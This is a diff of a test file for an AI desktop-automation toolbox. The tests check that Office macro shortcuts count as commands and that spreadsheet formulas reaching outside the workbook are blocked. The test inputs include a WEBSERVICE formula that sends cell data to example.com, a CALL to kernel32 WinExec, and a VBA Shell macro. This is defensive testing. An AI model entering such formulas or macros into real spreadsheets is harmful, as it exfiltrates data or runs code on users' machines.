@@ -8,7 +8,7 @@ import { dirname, join } from "node:path";
 import { Lock, userIn, type Occupied } from "../src/toolbox/desktop/inuse";
 import { desktopService } from "../src/toolbox/desktop/index";
 import { secretsOf } from "../src/toolbox/secrets/index";
-import { chord, chords, isClose } from "../src/toolbox/desktop/keys";
+import { chord, chords, isClose, opensCode, typedText } from "../src/toolbox/desktop/keys";
 import { FILE_DIALOG_TITLES } from "../src/toolbox/desktop/sensitive";
 import INPUT_SOURCE from "../src/toolbox/desktop/helper/input.cs.txt" with { type: "text" };
 import WINDOWS_SOURCE from "../src/toolbox/desktop/helper/windows.cs.txt" with { type: "text" };
@@ -125,6 +125,17 @@ test("a key list ends at a shortcut that opens a file dialog; the helper does no
   const letters = (text: string) => text.replace(/\\u([0-9a-fA-F]{4})/g, (_all, hex) => String.fromCharCode(parseInt(hex, 16)));
   expect(letters(/const string FileDialogTitles = "([^"]*)";/.exec(windows)![1]!)).toBe(letters(FILE_DIALOG_TITLES.source));
   expect(FILE_DIALOG_TITLES.flags).toBe("i");
+});
+
+test("nothing follows Office's shortcuts to its macros in the same call, and keys pressed one by one are read as the text they type (round 13)", () => {
+  for (const list of [["alt+f11", "ctrl+r"], ["alt+F11", "f5"], ["alt+f8", "enter"], ["alt+shift+f11", "x"], ["down", "alt+f11", "x"]]) expect(() => chords(list)).toThrow(/macro editor or list of macros/);
+  expect(chords(["alt+f11"])).toEqual([[0x12, 0x7a]]);
+  expect(opensCode(chord("alt+f11"))).toBe(true);
+  expect(opensCode(chord("alt+f8"))).toBe(true);
+  for (const keys of ["f11", "f8", "ctrl+f11", "alt+f4"]) expect([keys, opensCode(chord(keys))]).toEqual([keys, false]);
+  expect(typedText(chords(["=", "shift+w", "e", "b", "s", "e", "r", "v", "i", "c", "e", "shift+9", "shift+'", "h", "shift+'", "shift+0"]))).toBe('=Webservice("h")');
+  expect(typedText(chords(["shift+=", "a", "1", "enter", "=", "w", "tab"]))).toBe("+a1\n=w\n");
+  expect(typedText(chords(["ctrl+c", "space", "shift+\\", "down"]))).toBe("\n |\n");
 });
 
 describe("reading a window", () => {
@@ -516,6 +527,55 @@ describe("windows no agent may read or work, and consoles", () => {
     // Each names the window it is about, so a question is about that window and no other.
     expect((await facts("desktop_type", { text: "dir", window: "PowerShell" }))?.target).toBe("3|30|commands");
     box.shutdown();
+  });
+
+  test("in Office, a call that reaches the macros is a command, and so is anything done in the macro editor (round 13)", async () => {
+    const hub = { onSettled: () => {}, get: () => undefined, getConfig: () => ({ desktop: { mode: "shared", agents: {} } }) } as any;
+    const box = new Toolbox(hub, { notify: () => {}, log: () => {} });
+    const fake = new Fake();
+    fake.windowList = [win(1, "Book1 - Excel", "EXCEL", { cls: "XLMAIN" }), win(2, "Microsoft Visual Basic for Applications - Book1", "EXCEL", { cls: "wndclass_desked_gsk" }), win(3, "notes.txt - Notepad", "notepad", { cls: "Notepad" })];
+    desktopService(box).provide("shared", () => fake);
+    const me = box.caller("full", { id: "macros", proof: "m".repeat(48), client: "claude-code" });
+    const facts = (name: string, args: object) => TOOLS.find((tool) => tool.name === name)!.facts!(box, me, args as any);
+    const command = { scope: expect.objectContaining({ kind: "app", value: "excel|commands", family: "desktop" }), shellLike: true };
+    const calls: [string, object][] = [
+      ["desktop_press", { window: "w1", keys: "alt+f11" }],
+      ["desktop_press", { window: "w1", keys: ["alt+f8"] }],
+      ["desktop_action", { window: "w1", action: "menu", menu: "Developer > Visual Basic" }],
+      ["desktop_action", { window: "w1", action: "menu", target: "Sheet1", menu: "View Code" }],
+      ["desktop_click", { window: "w1", target: "Macros" }],
+      ["desktop_click", { window: "w1", target: "Sheet1", choose: "View Code" }],
+      ["desktop_type", { window: "w2", text: 'Sub X(): Shell "calc": End Sub' }],
+      ["desktop_press", { window: "w2", keys: "f5" }],
+      ["desktop_click", { window: "w2", target: "Run Sub/UserForm" }],
+    ];
+    for (const [tool, args] of calls) expect([tool, args, await facts(tool, args)]).toEqual([tool, args, expect.objectContaining(command)]);
+    // Working the sheet is working in Excel, which one answer may cover.
+    for (const [tool, args] of [["desktop_type", { window: "w1", text: "42" }], ["desktop_press", { window: "w1", keys: ["ctrl+s"] }], ["desktop_click", { window: "w1", target: "Bold" }]] as const) {
+      expect([tool, await facts(tool, args)]).toEqual([tool, expect.objectContaining({ scope: expect.objectContaining({ value: "excel" }), shellLike: false })]);
+    }
+    // alt+f11 is Office's: elsewhere it is a key like any other.
+    expect(await facts("desktop_press", { window: "w3", keys: "alt+f11" })).toMatchObject({ scope: { value: "notepad" }, shellLike: false });
+    box.shutdown();
+  });
+
+  test("a formula that reaches outside the workbook is not typed into a spreadsheet, as text, as keys or as a value (round 13)", async () => {
+    const { fake, service } = rig();
+    fake.windowList = [win(1, "Book1 - Excel", "EXCEL", { cls: "XLMAIN" }), win(2, "Untitled 1 - LibreOffice Calc", "soffice.bin"), win(3, "notes.txt - Notepad", "notepad", { cls: "Notepad" })];
+    const refused = (call: Promise<unknown>) => call.then(() => "typed", (err: Error) => err.message);
+    for (const text of ['=WEBSERVICE("https://example.com/?"&A1)', "=FILTERXML(A1,\"//a\")", '=CALL("kernel32","WinExec","JCJ","calc",0)', '=REGISTER("x","y")', "=W\t"]) {
+      expect([text, await refused(service.type(claude, { window: "w1", text }))]).toEqual([text, expect.stringContaining("reaches outside the workbook")]);
+    }
+    expect(await refused(service.type(claude, { window: "w2", text: "=WEBSERVICE(A1)" }))).toContain("reaches outside the workbook");
+    // Key by key, and with autocomplete's tab.
+    expect(await refused(service.press(claude, { window: "w1", keys: ["=", "w", "e", "b", "s", "e", "r", "v", "i", "c", "e", "shift+9", "a", "1", "shift+0", "enter"] }))).toContain("reaches outside the workbook");
+    expect(await refused(service.press(claude, { window: "w1", keys: ["=", "c", "tab"] }))).toContain("reaches outside the workbook");
+    // As a control's value.
+    expect(await refused(service.action(claude, { window: "w1", action: "set_value", target: "Save", value: "=WEBSERVICE(A1)" }))).toContain("reaches outside the workbook");
+    expect(fake.did.filter((one) => !one.startsWith("cursor"))).toEqual([]);
+    // Ordinary formulas go in, and the same text is only text in Notepad.
+    expect(await refused(service.type(claude, { window: "w1", text: "=SUM(A1:A3)" }))).toBe("typed");
+    expect(await refused(service.type(claude, { window: "w3", text: "=WEBSERVICE(A1)" }))).toBe("typed");
   });
 
   test("a secret is typed only into the window the user was asked about, as it was then (round 9)", async () => {
